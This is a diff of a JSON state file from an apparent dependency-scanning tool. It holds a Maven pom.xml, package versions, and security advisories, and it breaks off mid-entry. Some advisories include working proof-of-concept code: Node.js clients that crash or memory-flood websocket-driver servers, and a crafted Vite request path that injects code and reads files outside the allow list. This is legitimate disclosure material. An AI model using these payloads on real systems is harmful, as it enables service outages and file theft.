-->\n\t\t<dependency>\n\t\t\t<groupId>io.micrometer</groupId>\n\t\t\t<artifactId>micrometer-tracing-bridge-brave</artifactId>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>io.zipkin.reporter2</groupId>\n\t\t\t<artifactId>zipkin-reporter-brave</artifactId>\n\t\t</dependency>\n\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-aop</artifactId>\n\t\t</dependency>\n\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-data-jpa</artifactId>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-web</artifactId>\n\t\t</dependency>\n\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-validation</artifactId>\n\t\t</dependency>\n\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-cache</artifactId>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-data-redis</artifactId>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>com.fasterxml.jackson.datatype</groupId>\n\t\t\t<artifactId>jackson-datatype-hibernate6</artifactId>\n\t\t</dependency>\n\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-devtools</artifactId>\n\t\t\t<scope>runtime</scope>\n\t\t\t<optional>true</optional>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-docker-compose</artifactId>\n\t\t\t<scope>runtime</scope>\n\t\t\t<optional>true</optional>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.postgresql</groupId>\n\t\t\t<artifactId>postgresql</artifactId>\n\t\t\t<version>42.7.12</version>\n\t\t\t<scope>runtime</scope>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.projectlombok</groupId>\n\t\t\t<artifactId>lombok</artifactId>\n\t\t\t<optional>true</optional>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-test</artifactId>\n\t\t\t<scope>test</scope>\n\t\t</dependency>\n\n\t\t<dependency>\n\t\t\t<groupId>org.mapstruct</groupId>\n\t\t\t<artifactId>mapstruct</artifactId>\n\t\t\t<version>1.6.3</version>\n\t\t</dependency>\n\n\t\t<!-- Hypersistence Utils for JSONB support -->\n\t\t<dependency>\n\t\t\t<groupId>io.hypersistence</groupId>\n\t\t\t<artifactId>hypersistence-utils-hibernate-63</artifactId>\n\t\t\t<version>3.15.4</version>\n\t\t</dependency>\n\n\t<dependency>\n\t\t<groupId>org.springdoc</groupId>\n\t\t<artifactId>springdoc-openapi-starter-webmvc-ui</artifactId>\n\t\t<version>2.9.0</version>\n\t</dependency>\n\n\t\t<!-- Email Module Dependencies -->\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-amqp</artifactId>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-mail</artifactId>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-thymeleaf</artifactId>\n\t\t</dependency>\n\n\t\t<!-- WebSocket + STOMP -->\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-websocket</artifactId>\n\t\t</dependency>\n\n\t\t<!-- HTML sanitization (XSS önleme) -->\n\t\t<dependency>\n\t\t\t<groupId>org.jsoup</groupId>\n\t\t\t<artifactId>jsoup</artifactId>\n\t\t\t<version>1.23.2</version>\n\t\t</dependency>\n\n\t\t<!-- Spring Security -->\n\t\t<dependency>\n\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t<artifactId>spring-boot-starter-security</artifactId>\n\t\t</dependency>\n\n\t\t<!-- JWT -->\n\t\t<dependency>\n\t\t\t<groupId>io.jsonwebtoken</groupId>\n\t\t\t<artifactId>jjwt-api</artifactId>\n\t\t\t<version>0.13.0</version>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>io.jsonwebtoken</groupId>\n\t\t\t<artifactId>jjwt-impl</artifactId>\n\t\t\t<version>0.13.0</version>\n\t\t\t<scope>runtime</scope>\n\t\t</dependency>\n\t\t<dependency>\n\t\t\t<groupId>io.jsonwebtoken</groupId>\n\t\t\t<artifactId>jjwt-jackson</artifactId>\n\t\t\t<version>0.13.0</version>\n\t\t\t<scope>runtime</scope>\n\t\t</dependency>\n\n\t\t<!-- CVE-2025-48924 (Uncontrolled Recursion) fix — springdoc/swagger-core transitively\n\t\t     pulls an older commons-lang3; pin explicitly to a patched version. -->\n\t\t<dependency>\n\t\t\t<groupId>org.apache.commons</groupId>\n\t\t\t<artifactId>commons-lang3</artifactId>\n\t\t\t<version>3.20.0</version>\n\t\t</dependency>\n\t</dependencies>\n\n\t<build>\n\t\t<plugins>\n\t\t\t<plugin>\n\t\t\t\t<groupId>org.apache.maven.plugins</groupId>\n\t\t\t\t<artifactId>maven-compiler-plugin</artifactId>\n\t\t\t\t<configuration>\n\t\t\t\t\t<annotationProcessorPaths>\n\t\t\t\t\t\t<path>\n\t\t\t\t\t\t\t<groupId>org.projectlombok</groupId>\n\t\t\t\t\t\t\t<artifactId>lombok</artifactId>\n\t\t\t\t\t\t\t<version>${lombok.version}</version>\n\t\t\t\t\t\t</path>\n\t\t\t\t\t\t<path>\n\t\t\t\t\t\t\t<groupId>org.projectlombok</groupId>\n\t\t\t\t\t\t\t<artifactId>lombok-mapstruct-binding</artifactId>\n\t\t\t\t\t\t\t<version>0.2.0</version>\n\t\t\t\t\t\t</path>\n\t\t\t\t\t\t<path>\n\t\t\t\t\t\t\t<groupId>org.mapstruct</groupId>\n\t\t\t\t\t\t\t<artifactId>mapstruct-processor</artifactId>\n\t\t\t\t\t\t\t<version>1.6.3</version>\n\t\t\t\t\t\t</path>\n\t\t\t\t\t</annotationProcessorPaths>\n\t\t\t\t</configuration>\n\t\t\t</plugin>\n\t\t\t<plugin>\n\t\t\t\t<groupId>org.springframework.boot</groupId>\n\t\t\t\t<artifactId>spring-boot-maven-plugin</artifactId>\n\t\t\t\t<configuration>\n\t\t\t\t\t<excludes>\n\t\t\t\t\t\t<exclude>\n\t\t\t\t\t\t\t<groupId>org.projectlombok</groupId>\n\t\t\t\t\t\t\t<artifactId>lombok</artifactId>\n\t\t\t\t\t\t</exclude>\n\t\t\t\t\t</excludes>\n\t\t\t\t</configuration>\n\t\t\t</plugin>\n\t\t\t<plugin>\n\t\t\t\t<groupId>org.sonarsource.scanner.maven</groupId>\n\t\t\t\t<artifactId>sonar-maven-plugin</artifactId>\n\t\t\t\t<version>4.0.0.4121</version>\n\t\t\t</plugin>\n\t\t</plugins>\n\t</build>\n</project>\n"
     },
@@ -2186,15 +2537,15 @@
       "verifyCommand": "flutter analyze --no-fatal-infos && flutter test",
       "deployCommand": "gh workflow run release-mobile.yml",
       "deployTarget": "GitHub Actions",
-      "lastScanAt": "2026-12-16T08:11:37.893Z",
-      "nextScanAt": "2026-12-16T17:30:00.000Z",
+      "lastScanAt": "2026-12-16T18:23:19.072Z",
+      "nextScanAt": "2026-12-17T17:30:00.000Z",
       "lastDeployAt": null,
       "status": "HEALTHY",
       "packages": [
         {
           "name": "cupertino_icons",
           "rawSpec": "^1.0.8",
-          "cleanVersion": "1.0.9",
+          "cleanVersion": "1.0.8",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2224,7 +2575,7 @@
         {
           "name": "provider",
           "rawSpec": "^6.1.5+1",
-          "cleanVersion": "6.1.5+1",
+          "cleanVersion": "6.1.5",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2304,7 +2655,7 @@
         {
           "name": "url_launcher",
           "rawSpec": "^6.3.2",
-          "cleanVersion": "6.3.3",
+          "cleanVersion": "6.3.2",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2324,7 +2675,7 @@
         {
           "name": "flutter_webrtc",
           "rawSpec": "1.6.2+hotfix.4",
-          "cleanVersion": "1.6.2+hotfix.4",
+          "cleanVersion": "1.6.2",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2358,40 +2709,60 @@
   ],
   "newsFeed": [
     {
-      "id": "GHSA-mxfr-rg9v-vp3c",
-      "cveId": "CVE-2026-144303",
-      "title": "websocket-driver: websocket-driver: Server crash triggered by client sending message data in the same TCP chunk as request headers",
-      "summary": "### Summary\n\nA WebSocket server implemented using `websocket-driver` can be made to crash by a remote client sending WebSocket message data in the TCP chunk as its handshake request headers.\n\n### Details\n\nThe `websocket.http()` driver constructor is designed to be used with the Node HTTP `upgrade` event, which yields an HTTP request, the bare TCP socket, and a buffer containing the request body to the event listener. The documentation instructs users to pass the request body to the driver, before calling `start()` on it, like so:\n\n```js\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n  let driver = websocket.http(request)\n  driver.io.write(body)\n  // set up event listeners...\n  driver.start()\n})\n```\n\nThis API was originally designed to deal with the Draft 76 handshake, which included an 8-byte body as part of the handshake data. When this version is in use, the driver handles this sequence of calls correctly.\n\nWhen the RFC 6455 standard protocol is in use, `body` should typically be empty, since clients should not send messages before the handshake completes. However, if `body` is not empty, then passing it to `driver.io.write()` before calling `driver.start()` triggers an exception due to the parser not being initialised. This exception crashes the process.\n\nThis has been mitigated by buffering this input and parsing it when `start()` is called, so that any data received before `start()` is called is not lost. This buffering is subject to the `maxLength` configuration parameter so clients cannot abuse this to grow the server's buffer indefinitely.\n\n### Proof of concept\n\nGiven a server set up as follows:\n\n```js\nconst http = require('http')\nconst websocket = require('websocket-driver')\n\nlet server = http.createServer()\n\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n\n  let driver = websocket.http(request)\n\n  driver.io.write(body)\n  socket.pipe(driver.io).pipe(socket)\n\n  driver.messages.on('data', (m) => console.log({ m }))\n\n  driver.start()\n})\n\nserver.listen(5077, '127.0.0.1')\n```\n\nThe following client opens a connection and constructs a buffer containing WebSocket handshake headers immediately followed by a WebSocket message. It writes this buffer to the socket as a single chunk.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nlet httpMessage = Buffer.from(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\n// FIN = 1, mask key 00 00 00 00, payload 'a'\nlet maskedTextFrame = Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61])\n\n// the frame is sent in the same write as the handshake,\n// so it arrives in the `body` (head) argument of the 'upgrade' event\nsocket.write(Buffer.concat([httpMessage, maskedTextFrame]))\nsocket.on('error', () => {})\n```\n\nOn receiving this chunk, the server immediately crashes. After patching, the server prints the message the client sent.\n\n### Impact\n\nAn unauthenticated remote client can crash any Node.js process that follows the README's \"Server-side with HTTP\" example, with a single TCP write.",
-      "details": "### Summary\n\nA WebSocket server implemented using `websocket-driver` can be made to crash by a remote client sending WebSocket message data in the TCP chunk as its handshake request headers.\n\n### Details\n\nThe `websocket.http()` driver constructor is designed to be used with the Node HTTP `upgrade` event, which yields an HTTP request, the bare TCP socket, and a buffer containing the request body to the event listener. The documentation instructs users to pass the request body to the driver, before calling `start()` on it, like so:\n\n```js\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n  let driver = websocket.http(request)\n  driver.io.write(body)\n  // set up event listeners...\n  driver.start()\n})\n```\n\nThis API was originally designed to deal with the Draft 76 handshake, which included an 8-byte body as part of the handshake data. When this version is in use, the driver handles this sequence of calls correctly.\n\nWhen the RFC 6455 standard protocol is in use, `body` should typically be empty, since clients should not send messages before the handshake completes. However, if `body` is not empty, then passing it to `driver.io.write()` before calling `driver.start()` triggers an exception due to the parser not being initialised. This exception crashes the process.\n\nThis has been mitigated by buffering this input and parsing it when `start()` is called, so that any data received before `start()` is called is not lost. This buffering is subject to the `maxLength` configuration parameter so clients cannot abuse this to grow the server's buffer indefinitely.\n\n### Proof of concept\n\nGiven a server set up as follows:\n\n```js\nconst http = require('http')\nconst websocket = require('websocket-driver')\n\nlet server = http.createServer()\n\nserver.on('upgrade', (request, socket, body) => {\n  if (!websocket.isWebSocket(request)) return\n\n  let driver = websocket.http(request)\n\n  driver.io.write(body)\n  socket.pipe(driver.io).pipe(socket)\n\n  driver.messages.on('data', (m) => console.log({ m }))\n\n  driver.start()\n})\n\nserver.listen(5077, '127.0.0.1')\n```\n\nThe following client opens a connection and constructs a buffer containing WebSocket handshake headers immediately followed by a WebSocket message. It writes this buffer to the socket as a single chunk.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nlet httpMessage = Buffer.from(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\n// FIN = 1, mask key 00 00 00 00, payload 'a'\nlet maskedTextFrame = Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61])\n\n// the frame is sent in the same write as the handshake,\n// so it arrives in the `body` (head) argument of the 'upgrade' event\nsocket.write(Buffer.concat([httpMessage, maskedTextFrame]))\nsocket.on('error', () => {})\n```\n\nOn receiving this chunk, the server immediately crashes. After patching, the server prints the message the client sent.\n\n### Impact\n\nAn unauthenticated remote client can crash any Node.js process that follows the README's \"Server-side with HTTP\" example, with a single TCP write.",
+      "id": "GHSA-p4f5-76q4-ffq7",
+      "cveId": "CVE-2026-140097",
+      "title": "vite: Vite: Network-exposed development server permits remote code execution",
+      "summary": "### Summary\n\nBy sending an HTTP request to the dev server, a arbitrary code execution was possible.\n\n### Impact\n\nOnly apps that match the following condition are affected:\n\n- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n\n### Details\n\nVite's resolver plugin has `__vite-browser-external:<suffix>` virtual module and `__vite-optional-peer-dep:<suffix>` virtual module. These modules embedded the module ID, which is derived from the URL, without escaping. The `<suffix>` can be any value, so any code was able to be injected in those modules.\n\nSince Vite trusts the module code, there was two problems with this injection.\n\nFirst, the modules referenced by a module are allowed for the `server.fs` check. For example, if the attacker injects `import '/path/to/some-secret-file.txt'`, `/path/to/some-secret-file.txt` can be fetched.\n\nSecond, Vite uses `eval` to extract the value in the module code for `new Worker` and `import.meta.glob`. By using that functionality, the attacker can make Vite evaluate the injected code on the server. Vite prevents some module / global variables like `exports`, `require` to avoid bugs, but because this is not a security boundary, there's a bypass like `globalThis.process.getBuiltinModule`.\n\n### PoC\n\n```sh\nprintf 'CANARY-SECRET-not-valid-js\\n' > /tmp/decoy-secret.txt   # outside the project\nvite\n```\n`/tmp/decoy-secret.txt` stands in for any sensitive file outside the allow list.\n\n1. Check that the target is correctly blocked. `GET /@fs/tmp/decoy-secret.txt` returns 403 Restricted (\"outside of Vite serving allow list\").\n2. Perform the injection. Send a request carrying the crafted id (it is shown decoded. \\n are real newlines in the sent URL, percent-encoded on the wire):\n   ```\n   GET /@id/__vite-browser-external:`);}});\n   import '/@fs/tmp/decoy-secret.txt';\n   var z=new Proxy({}, {get(_, key) {throw new Error(`?import\n   ```\n   This pulls `/tmp/decoy-secret.txt` into the module graph.\n3. Extract the file. `GET /@fs/tmp/decoy-secret.txt` returns the content in the body (`CANARY-SECRET-not-valid-js`).\n\n### Notes on the fixes\n\nThe vulnerable code in v8 lives in the Rolldown binary. The code is only meant to be used by Vite and thus the report is not linked to Rolldown. Vite 8.3.7 and Vite 8.2.5 relies on the fix in Rolldown 1.2.17. Vite 8.1.7 relies on the fix in Rolldown 1.1.7.",
+      "details": "### Summary\n\nBy sending an HTTP request to the dev server, a arbitrary code execution was possible.\n\n### Impact\n\nOnly apps that match the following condition are affected:\n\n- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n\n### Details\n\nVite's resolver plugin has `__vite-browser-external:<suffix>` virtual module and `__vite-optional-peer-dep:<suffix>` virtual module. These modules embedded the module ID, which is derived from the URL, without escaping. The `<suffix>` can be any value, so any code was able to be injected in those modules.\n\nSince Vite trusts the module code, there was two problems with this injection.\n\nFirst, the modules referenced by a module are allowed for the `server.fs` check. For example, if the attacker injects `import '/path/to/some-secret-file.txt'`, `/path/to/some-secret-file.txt` can be fetched.\n\nSecond, Vite uses `eval` to extract the value in the module code for `new Worker` and `import.meta.glob`. By using that functionality, the attacker can make Vite evaluate the injected code on the server. Vite prevents some module / global variables like `exports`, `require` to avoid bugs, but because this is not a security boundary, there's a bypass like `globalThis.process.getBuiltinModule`.\n\n### PoC\n\n```sh\nprintf 'CANARY-SECRET-not-valid-js\\n' > /tmp/decoy-secret.txt   # outside the project\nvite\n```\n`/tmp/decoy-secret.txt` stands in for any sensitive file outside the allow list.\n\n1. Check that the target is correctly blocked. `GET /@fs/tmp/decoy-secret.txt` returns 403 Restricted (\"outside of Vite serving allow list\").\n2. Perform the injection. Send a request carrying the crafted id (it is shown decoded. \\n are real newlines in the sent URL, percent-encoded on the wire):\n   ```\n   GET /@id/__vite-browser-external:`);}});\n   import '/@fs/tmp/decoy-secret.txt';\n   var z=new Proxy({}, {get(_, key) {throw new Error(`?import\n   ```\n   This pulls `/tmp/decoy-secret.txt` into the module graph.\n3. Extract the file. `GET /@fs/tmp/decoy-secret.txt` returns the content in the body (`CANARY-SECRET-not-valid-js`).\n\n### Notes on the fixes\n\nThe vulnerable code in v8 lives in the Rolldown binary. The code is only meant to be used by Vite and thus the report is not linked to Rolldown. Vite 8.3.7 and Vite 8.2.5 relies on the fix in Rolldown 1.2.17. Vite 8.1.7 relies on the fix in Rolldown 1.1.7.",
       "ecosystem": "npm",
-      "affectedPackage": "websocket-driver",
-      "vulnerableRange": "< 0.8.3",
-      "safeVersion": "0.8.3",
-      "severity": "HIGH",
-      "cvssScore": 8.1,
-      "publishedAt": "2026-12-04T21:54:48Z",
+      "affectedPackage": "vite",
+      "vulnerableRange": ">= 8.0.0, < 8.3.7",
+      "safeVersion": "8.3.7",
+      "severity": "CRITICAL",
+      "cvssScore": 9.4,
+      "publishedAt": "2026-12-16T17:26:37Z",
       "source": "OSV.dev",
-      "url": "https://github.com/faye/websocket-driver-node/security/advisories/GHSA-mxfr-rg9v-vp3c",
+      "url": "https://github.com/vitejs/vite/security/advisories/GHSA-p4f5-76q4-ffq7",
       "impactedProjectIds": [
         "elly-admin",
         "elly-tenant"
       ]
     },
     {
-      "id": "GHSA-pgmr-8h6h-x8vv",
-      "cveId": "CVE-2026-144302",
-      "title": "websocket-driver: websocket-driver: Memory exhaustion triggered by client continuing to send message data after the server sent a Close frame",
-      "summary": "### Summary\n\nA WebSocket server built using `websocket-driver` can be made to buffer data from the client beyond the limit set by `maxLength`, if it attempts to close the socket but the client ignores this request and continues to send data on a half-open socket.\n\n### Details\n\nWhen a `websocket-driver` instance calls `close()`, this has the effect of sending a WebSocket Close frame to the other peer. The peer should respond with its own Close frame and then both parties should close the connection.\n\nIf the client ignores the Close frame, and instead continues to send message data, the server will continue to process this data (as it is listening for the client's Close response). However, it does not validate messages as it normally would and fails to reject messages that exceed `maxLength`. This happens even if the server closes the TCP socket, as the client can take advantage of TCP's half-open behaviour to keep sending data.\n\nThe client can abuse this to make the server buffer an indefinite volume of data, ignoring the `maxLength` setting, until it runs out of memory and crashes.\n\nThis was caused by the driver not enforcing validating on incoming messages. It has been mitigated by making the `close()` method put the parser in a state where `maxLength` will still be enforced, and a too-large message will result in it failing the connection.\n\n### Proof of concept\n\nGiven a server configured as follows, which responds to an incoming message by invoking `driver.close()`:\n\n```js\nconst net = require('net')\nconst websocket = require('websocket-driver')\n\nlet server = net.createServer((connection) => {\n  let driver = websocket.server()\n\n  driver.on('connect', () => {\n    if (websocket.isWebSocket(driver)) driver.start()\n  })\n  driver.on('close', () => connection.end())\n\n  connection.pipe(driver.io).pipe(connection)\n\n  // the application starts the closing handshake, e.g. it rejects a message\n  driver.on('message', () => driver.close())\n})\n\nserver.listen(5077, '127.0.0.1')\n\n// observation only: external memory held by ArrayBuffers (MiB)\nsetInterval(() => {\n  let MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)\n  console.log('ArrayBuffers (MiB): ' + MiB)\n}, 1000)\n```\n\nA client may connect to this server, send a WebSocket handshake, followed by a simple message, triggering the server's `close()` call. After this, it ignores the server's request to close the socket and instead initiates the sending of a very large message, beyond the size limit normally allowed by the server.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nsocket.write(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\nsocket.once('data', () => {\n  // masked text frame, FIN = 1, payload 'a' -> server replies with a Close frame\n  socket.write(Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61]))\n\n  socket.once('data', () => {\n    // ignore the Close frame\n    // masked binary frame, FIN = 1, 64-bit payload length = 2^53 - 1\n    socket.write(Buffer.from([0x82, 0xff, 0x00, 0x1f, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0, 0, 0, 0]))\n\n    let chunk = Buffer.alloc(1 << 20)\n    let flood = () => {\n      while (socket.write(chunk)) {}\n      socket.once('drain', flood)\n    }\n    flood()\n  })\n})\n\nsocket.on('error', () => {})\n```\n\nWhen this client connects, the server's memory use will grow indefinitely. After patching, the server rejects the large message and its memory use remains stable.\n\n### Impact\n\nAfter a server calls `driver.close()`, an unauthenticated client that ignores the Close frame can make the server buffer unlimited data until it runs out of memory.",
-      "details": "### Summary\n\nA WebSocket server built using `websocket-driver` can be made to buffer data from the client beyond the limit set by `maxLength`, if it attempts to close the socket but the client ignores this request and continues to send data on a half-open socket.\n\n### Details\n\nWhen a `websocket-driver` instance calls `close()`, this has the effect of sending a WebSocket Close frame to the other peer. The peer should respond with its own Close frame and then both parties should close the connection.\n\nIf the client ignores the Close frame, and instead continues to send message data, the server will continue to process this data (as it is listening for the client's Close response). However, it does not validate messages as it normally would and fails to reject messages that exceed `maxLength`. This happens even if the server closes the TCP socket, as the client can take advantage of TCP's half-open behaviour to keep sending data.\n\nThe client can abuse this to make the server buffer an indefinite volume of data, ignoring the `maxLength` setting, until it runs out of memory and crashes.\n\nThis was caused by the driver not enforcing validating on incoming messages. It has been mitigated by making the `close()` method put the parser in a state where `maxLength` will still be enforced, and a too-large message will result in it failing the connection.\n\n### Proof of concept\n\nGiven a server configured as follows, which responds to an incoming message by invoking `driver.close()`:\n\n```js\nconst net = require('net')\nconst websocket = require('websocket-driver')\n\nlet server = net.createServer((connection) => {\n  let driver = websocket.server()\n\n  driver.on('connect', () => {\n    if (websocket.isWebSocket(driver)) driver.start()\n  })\n  driver.on('close', () => connection.end())\n\n  connection.pipe(driver.io).pipe(connection)\n\n  // the application starts the closing handshake, e.g. it rejects a message\n  driver.on('message', () => driver.close())\n})\n\nserver.listen(5077, '127.0.0.1')\n\n// observation only: external memory held by ArrayBuffers (MiB)\nsetInterval(() => {\n  let MiB = Math.round(process.memoryUsage().arrayBuffers / 1048576)\n  console.log('ArrayBuffers (MiB): ' + MiB)\n}, 1000)\n```\n\nA client may connect to this server, send a WebSocket handshake, followed by a simple message, triggering the server's `close()` call. After this, it ignores the server's request to close the socket and instead initiates the sending of a very large message, beyond the size limit normally allowed by the server.\n\n```js\nconst net = require('net')\n\nlet socket = net.connect(5077, '127.0.0.1')\n\nsocket.write(\n  'GET / HTTP/1.1\\r\\n' +\n  'Host: 127.0.0.1\\r\\n' +\n  'Connection: Upgrade\\r\\n' +\n  'Upgrade: websocket\\r\\n' +\n  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\\r\\n` +\n  'Sec-WebSocket-Version: 13\\r\\n' +\n  '\\r\\n'\n)\n\nsocket.once('data', () => {\n  // masked text frame, FIN = 1, payload 'a' -> server replies with a Close frame\n  socket.write(Buffer.from([0x81, 0x81, 0, 0, 0, 0, 0x61]))\n\n  socket.once('data', () => {\n    // ignore the Close frame\n    // masked binary frame, FIN = 1, 64-bit payload length = 2^53 - 1\n    socket.write(Buffer.from([0x82, 0xff, 0x00, 0x1f, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0, 0, 0, 0]))\n\n    let chunk = Buffer.alloc(1 << 20)\n    let flood = () => {\n      while (socket.write(chunk)) {}\n      socket.once('drain', flood)\n    }\n    flood()\n  })\n})\n\nsocket.on('error', () => {})\n```\n\nWhen this client connects, the server's memory use will grow indefinitely. After patching, the server rejects the large message and its memory use remains stable.\n\n### Impact\n\nAfter a server calls `driver.close()`, an unauthenticated client that ignores the Close frame can make the server buffer unlimited data until it runs out of memory.",
+      "id": "GHSA-f86p-h4j2-7qgj",
+      "cveId": "CVE-2026-116583",
+      "title": "seroval: Seroval: Code injection through a typed array's own constructor property",
+      "summary": "### Summary\n\nseroval writes a typed array as a call to its constructor. In affected versions, the constructor name in the output is read from a property that data on the value can replace, and it is written without checks. A typed array that received properties from untrusted data can then put arbitrary code into the serialized output.\n\n### Details\n\nVersion 1.6.0 changed how seroval finds the class of an object, so that objects with their own `constructor` property serialize correctly. Typed arrays still took the constructor name from the value itself, so the name could come from the untrusted property instead of the array's real type.\n\nThese functions are affected:\n\n- `serialize`, `serializeAsync`\n- `crossSerialize`, `crossSerializeAsync`, `crossSerializeStream`\n- the `Serializer` class\n- `compileJSON`\n\n`fromJSON` and `fromCrossJSON` are not affected: they only accept the names of the built-in typed arrays. With the `compactArrayBufferViews` option, the same lookup throws a `TypeError` instead of writing code.\n\n### Impact\n\nAn application is affected only when it serializes a typed array that has an own `constructor` property set from untrusted data. That requires code that copies properties from untrusted objects onto a typed array. This is unusual, so the severity is rated Low, even though the result is script execution in the page that receives the output.\n\n### Patches\n\nFixed in 1.6.11. The constructor name now comes from the array's internal type, which properties on the value cannot change. `compactArrayBufferViews` uses the real type as well.\n\n### Workarounds\n\nIf you cannot upgrade, do not copy properties from untrusted objects onto typed arrays, or remove an own `constructor` property from a typed array before serializing it.",
+      "details": "### Summary\n\nseroval writes a typed array as a call to its constructor. In affected versions, the constructor name in the output is read from a property that data on the value can replace, and it is written without checks. A typed array that received properties from untrusted data can then put arbitrary code into the serialized output.\n\n### Details\n\nVersion 1.6.0 changed how seroval finds the class of an object, so that objects with their own `constructor` property serialize correctly. Typed arrays still took the constructor name from the value itself, so the name could come from the untrusted property instead of the array's real type.\n\nThese functions are affected:\n\n- `serialize`, `serializeAsync`\n- `crossSerialize`, `crossSerializeAsync`, `crossSerializeStream`\n- the `Serializer` class\n- `compileJSON`\n\n`fromJSON` and `fromCrossJSON` are not affected: they only accept the names of the built-in typed arrays. With the `compactArrayBufferViews` option, the same lookup throws a `TypeError` instead of writing code.\n\n### Impact\n\nAn application is affected only when it serializes a typed array that has an own `constructor` property set from untrusted data. That requires code that copies properties from untrusted objects onto a typed array. This is unusual, so the severity is rated Low, even though the result is script execution in the page that receives the output.\n\n### Patches\n\nFixed in 1.6.11. The constructor name now comes from the array's internal type, which properties on the value cannot change. `compactArrayBufferViews` uses the real type as well.\n\n### Workarounds\n\nIf you cannot upgrade, do not copy properties from untrusted objects onto typed arrays, or remove an own `constructor` property from a typed array before serializing it.",
       "ecosystem": "npm",
-      "affectedPackage": "websocket-driver",
-      "vulnerableRange": "< 0.8.3",
-      "safeVersion": "0.8.3",
-      "severity": "HIGH",
-      "cvssScore": 8.1,
-      "publishedAt": "2026-12-04T21:54:20Z",
+      "affectedPackage": "seroval",
+      "vulnerableRange": ">= 1.6.0, < 1.6.11",
+      "safeVersion": "1.6.11",
+      "severity": "MEDIUM",
+      "cvssScore": 5.8,
+      "publishedAt": "2026-10-28T21:17:36Z",
       "source": "OSV.dev",
-      "url": "https://github.com/faye/websocket-driver-node/security/advisories/GHSA-pgmr-8h6h-x8vv",
+      "url": "https://github.com/lxsmnsyc/seroval/security/advisories/GHSA-f86p-h4j2-7qgj",
+      "impactedProjectIds": [
+        "elly-admin",
+        "elly-tenant"
+      ]
+    },
+    {
+      "id": "GHSA-3924-r96c-gp9w",
+      "cveId": "CVE-2026-141514",
+      "title": "minimatch: minimatch: Proto Key Bypasses Cache-Key Weighting in minimatch's Shared Matcher Cache",
